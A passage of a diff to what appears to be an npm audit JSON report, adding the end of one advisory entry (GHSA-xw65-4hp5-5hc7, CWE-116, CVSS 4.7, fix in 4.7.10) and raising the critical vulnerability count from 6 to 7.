+      "github_advisory_id": "GHSA-xw65-4hp5-5hc7",
+      "recommendation": "Upgrade to version 4.7.10 or later",
+      "patched_versions": ">=4.7.10",
+      "updated": "2026-12-21T16:35:57.000Z",
+      "cvss": {
+        "score": 4.7,
+        "vectorString": "CVSS:3.1/AV:N/AC:H/PR:N/UI:R/S:C/C:L/I:L/A:N"
+      },
+      "cwe": [
+        "CWE-116"
+      ],
+      "url": "https://github.com/advisories/GHSA-xw65-4hp5-5hc7"
     }
   },
   "muted": [],
@@ -5331,7 +5423,7 @@
       "low": 7,
       "moderate": 42,
       "high": 63,
-      "critical": 6
+      "critical": 7
     },
     "dependencies": 1073,
     "devDependencies": 0,
